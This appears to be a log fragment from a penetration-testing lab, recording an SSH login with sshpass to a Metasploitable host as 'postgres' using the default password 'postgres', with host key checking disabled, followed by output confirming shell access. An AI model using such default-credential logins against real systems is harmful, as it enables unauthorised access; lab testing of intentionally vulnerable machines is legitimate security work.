@@ -1,0 +1,6 @@
+Command: sshpass -p postgres ssh -oStrictHostKeyChecking=no -oUserKnownHostsFile=/tmp/postgres_known_hosts -oHostKeyAlgorithms=+ssh-rsa -oPubkeyAcceptedKeyTypes=+ssh-rsa postgres@192.168.100.227 "id && hostname && uname -a"
+Output:
+uid=108(postgres) gid=117(postgres) groups=114(ssl-cert),117(postgres)
+metasploitable
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+Timestamp: 2026-03-04 05:40
